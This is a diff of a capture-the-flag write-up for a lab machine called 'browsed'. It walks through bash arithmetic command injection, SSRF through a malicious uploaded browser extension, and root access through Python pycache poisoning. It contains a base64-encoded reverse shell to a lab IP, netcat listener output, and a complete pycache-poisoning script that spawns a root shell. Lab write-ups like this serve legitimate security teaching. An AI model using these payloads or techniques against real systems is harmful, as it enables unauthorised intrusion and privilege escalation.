@@ -31,32 +31,34 @@ Before doing anything let's figure out the tech stack running in the website. Wa
 
 ![Wappalyzer fingerprint](/images/projects/browsed/Pasted%20image%2020260111185907.png)
 
-We can see that we are dealing with a php application, I then took a look at the functionalities, HTML source code and did passive recon on the website. I noticed this in the home page of the website, let's see what we can do.
+We can see that we are dealing with a php application,I then took a  look at the functionalities, html source code and did passive recon on the website.    
+I noticed this in the home page of the website, let's see what we can do
 
 ![Upload UI](/images/projects/browsed/Pasted%20image%2020260111185621.png)
 
-We can see that we can upload zipped extensions in the webapp, and after some looking around it turned out to be under the `/upload.php` endpoint. We can also see that we have some sample extensions in the web app in the `/sample.html` page. Those came very handy later on to get user access on the machine.
+We can see that we can upload zipped extensions in the webapp, and after some looking around it turned out to be under the `/upload.php` endpoint.
+We can also see that we have some sample extensions in the web app in the  `/sample.html` page. Those came very handy later on to get user access on the machine. 
 
 # User
 
-The target machine hosts a multi-layered web environment designed to simulate a browser extension testing environment. The application architecture can be divided into three distinct components: the public interface, the execution environment, and the hidden internal services.
+The target machine, hosts a multi-layered web environment designed to simulate a browser extension testing environment. The application architecture can be divided into three distinct components: the public interface, the execution environment, and the hidden internal services.
 
 ## Attack Chain Proof Of Concept
 
-In the debug output that I got after uploading a sample extension, I found an internal endpoint called `browsedinternals.htb` running on the server that turned out to be a gitea platform that exposed the source code for a flask app that was running but was still in production called `Markdown Previews`.
+In the debug output that I got after uploading a sample extension, I found an internal endpoint called  `browsedinternals.htb`  running on the server that turned out to be a gitea platform that exposed the source code for a flask app that was running but was still in production called `Markdown Previews`.
 
-### TL;DR
+### TL;DR 
 
-The flask app had a vulnerability that would lead to command injection which would guarantee initial access to the box. Here is what I found interesting about the source code:
+The flask app had a vulnerability that would lead to command injection which would guarantee initial access to the box, here is what I found interesting about the source code: 
 
 ![Flask routine check](/images/projects/browsed/2026-01-12_00-18.png)
 ![Arithmetic comparison](/images/projects/browsed/2026-01-12_00-21.jpg)
 
-The `/routines/<rid>` endpoint executes the `routines.sh` bash script that takes in the rid as argument and then uses arithmetic comparison on it to figure out what kind of routine to execute. But the thing about arithmetic in bash is that it can lead to command execution. We can pass in bash command wrapped in an array and it will be executed by the script. I first created a simple bash script to try to get a shell on my machine before trying to find a way to get a shell on the machine.
+The `/routines/<rid>` endpoint executes the `routines.sh` bash script  that takes in the rid as argument and then uses Arithmetic Comparison on it to figure out what kind of routine to execute. But the thing about arithmetic in bash is that it can lead to command execution. We can pass in bash command wrapped in an array and it will be executed by the script, I first created a simple bash script to try to get a shell on my machine before trying to find a way to get a shell on the machine. 
 
 ```bash
-# I created this bash script to test command injection on my machine before trying to exploit anything
-# I used my exegol container to set up the listener and get the connection 
+#I created this bash script to test command injection on my machine before trying to exploit anything
+#I used my exegol container to set up the listener and get the connection 
 dexter@lab-geek:~$ cat script.sh 
 #!/usr/bin/bash
 
@@ -65,9 +67,9 @@ if [[ "$1" -eq 100 ]]; then
     echo "bash is awesome!"
 fi
 dexter@lab-geek:~$ ./script.sh 'a[$(echo YmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi42OS85MDAxIDA+JjEn|base64 -d|bash)]'  
-# This is now hanging 
+#This is now hanging 
 
-# In another terminal i set up a listener 
+#In another terminal i set up a listener 
 [Jan 12, 2026 - 14:02:10 (CET)] exegol-D3xt3R browsed # nc -nvlp 9001  
 Ncat: Version 7.93 ( https://nmap.org/ncat )
 Ncat: Listening on :::9001
@@ -77,17 +79,19 @@ Ncat: Connection from 10.10.16.69:48084.
 dexter@lab-geek:~$ whoami
 whoami
 dexter 
+
 ```
 
-As we can see with a simple base64 encoded reverse shell payload I managed to get a reverse shell on my machine. We now need to find a way to exploit the internal app that the server is running.
+As we can see with a simple base64 encoded reverse shell payload I managed to get a reverse shell on my machine. 
+We now need to find a way to exploit the internal app that the server is running.
 
 ### Identifying SSRF
 
-Back to the main (visible) website we need to find a way to find an SSRF vulnerability to access the internal flask app.
+Back to the main (visible) website we need to find a way to find an ssrf vulnerabilty to access the internal flask app.   
+I started with downloading a sample extension, I looked into the source code and found a `manifest.json & file.js` files.
+I created  python script that would create a malicious zip file that has the same files (kept in the same format) and added a function in the background.js file that would try to connect to my pyhton HTTP server. If we get a connection on our listener we can confirm that there is an ssrf vulnerability (it all came down to finding out if the server is executing our javascript code or not).
 
-I started with downloading a sample extension. I looked into the source code and found `manifest.json` and `file.js` files. I created a python script that would create a malicious zip file that has the same files (kept in the same format) and added a function in the `background.js` file that would try to connect to my python HTTP server. If we get a connection on our listener we can confirm that there is an SSRF vulnerability (it all came down to finding out if the server is executing our javascript code or not).
-
-Here is the script that I used to generate the zip file that I later uploaded in the website.
+Here is the script that I used to generate the zip file,that I later uploaded in the website.  
 
 ```python
 import zipfile
@@ -157,9 +161,10 @@ def create_ssrf_probe():
 
 if __name__ == "__main__":
     create_ssrf_probe()
+
 ```
 
-After that I set up the python server and uploaded the zip file that we got and waited for the server to make the request.
+After that I set up the python server and uploaded the zip file that we got and waited for the server to make the request.  
 
 ```bash
 [Jan 12, 2026 - 15:09:17 (CET)] exegol-D3xt3R ssrf_poc # python3 ssrf.py       
@@ -174,9 +179,10 @@ Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
 10.10.8.1 - - [12/Jan/2026 15:10:04] code 404, message File not found
 10.10.8.1 - - [12/Jan/2026 15:10:04] "GET /callback?target=FLASK_APP&data=CiAgICA8aDE+<SNIP> HTTP/1.1" 404 -
 10.10.8.1 - - [12/Jan/2026 15:10:04] "GET /callback?target=GITEA_VHOST&data=PCFET0NUWVBFIGh0bWw<SNIP> HTTP/1.1" 404 -
+
 ```
 
-As we can see SSRF is confirmed; this means that we can send a malicious request to the `/routines/` directory to get a reverse shell.
+As we can see ssrf is confirmed, this means that we can send a malicious request to the `/routines/` directory to get a reverse shell.
 
 ### Initial access
 
@@ -361,9 +367,10 @@ def create_trojan_extension():
 
 if __name__ == "__main__":
     create_trojan_extension()
+
 ```
 
-After uploading the zip file that we created and setting up a listener we get a reverse shell as user `larry`.
+After uploading the zip file that we created and setting up a listener we get a reverse shell as  user `larry`.
 
 ```bash
 [Jan 11, 2026 - 23:28:38 (CET)] exegol-D3xt3R browsed # nc -nlvp 80                
@@ -377,15 +384,17 @@ bash: no job control in this shell
 larry@browsed:~/markdownPreview$ whoami
 whoami
 larry
+
 ```
 
-# Root
+# Root 
 
-The privilege escalation was pretty straight forward, it was a pycache poisoning vulnerability.
+The privilege escalation was pretty straight forward, it was a pycache poisoning vulnerability. 
 
-## Checking sudo privileges
+## Checking sudo privileges 
 
-I checked for sudo privs for user larry and saw that this user can run a custom python script that automates the lifecycle management of chrome extensions on the server. I took a look at the script and found nothing interesting with the privileges on the files. Talking of privileges, the `__pycache__` directory was writable by all the users in the system.
+I checked for sudo privs for user larry and saw that this user can run a custom python script that automates the lifecycle management of chrome extensions on the server. I took a look at the script and found nothing interesting with the privileges on the files. 
+Talking of privileges, the `__pycache__`  directory was writable by all the users in the system.
 
 ```bash
 larry@browsed:~/markdownPreview$ sudo -l 
@@ -405,11 +414,12 @@ drwxrwxr-x 5 root root 4096 Mar 23  2025 extensions
 -rwxrwxr-x 1 root root 2739 Mar 27  2025 extension_tool.py
 -rw-rw-r-- 1 root root 1245 Mar 23  2025 extension_utils.py
 drwxrwxrwx 2 root root 4096 Jan 11 17:15 __pycache__
+
 ```
 
 I created this script that reads the modification timestamp and file size of the legitimate protected custom script and then creates a python shell script that would override the `validate_manifest` function imported from the `extension_utils.py`, and then compile it to python bytecode and write it to `__pycache__`. Now if we successfully execute the script with sudo we should get a root shell.
 
-Here is the script that I created:
+Here is the script that I created: 
 
 ```python
 import os
@@ -421,6 +431,59 @@ TARGET_SOURCE = "/opt/extensiontool/extension_utils.py"
 CACHE_DIR = "/opt/extensiontool/__pycache__"
 TARGET_PYC = "extension_utils.cpython-312.pyc"
 MALICIOUS_PATH = os.path.join(CACHE_DIR, TARGET_PYC)
+
+print(f"[*] Targeting: {MALICIOUS_PATH}")
+
+# 1. Clone the timestamp from the original file
+# This convinces Python that our fake file is "fresh" and valid
+stats = os.stat(TARGET_SOURCE)
+mtime = int(stats.st_mtime)
+size = stats.st_size
+
+# 2. Define the Payload
+# We override validate_manifest since the tool calls it immediately
+payload_source = """
+import os
+def validate_manifest(path):
+    print("[+] PWNED! Spawning Root Shell...")
+    os.system("/bin/bash")
+    exit(0)
+
+def clean_temp_files(x):
+    pass
+"""
+
+# 3. Compile and Patch
+with open("pwn.py", "w") as f:
+    f.write(payload_source)
+
+py_compile.compile("pwn.py", cfile="pwn.pyc")
+
+with open("pwn.pyc", "rb") as f:
+    header = f.read(16)
+    bytecode = f.read()
+
+# Inject the stolen timestamp into the header
+new_header = header[:8] + struct.pack("<I", mtime) + struct.pack("<I", size)
+
+# 4. Inject into the cache directory
+if os.path.exists(MALICIOUS_PATH):
+    os.remove(MALICIOUS_PATH)
+
+with open(MALICIOUS_PATH, "wb") as f:
+    f.write(new_header + bytecode)
+
+print("[+] Poisoning Complete. Ready to trigger.")
+
 ```
 
-(Full script omitted for brevity.)
+It might take a few tries but it will work.
+
+```bash
+larry@browsed:/tmp$ sudo /opt/extensiontool/extension_tool.py --ext Timer 
+sudo /opt/extensiontool/extension_tool.py --ext Timer 
+whoami
+root
+```
+
+Happy Pwning !
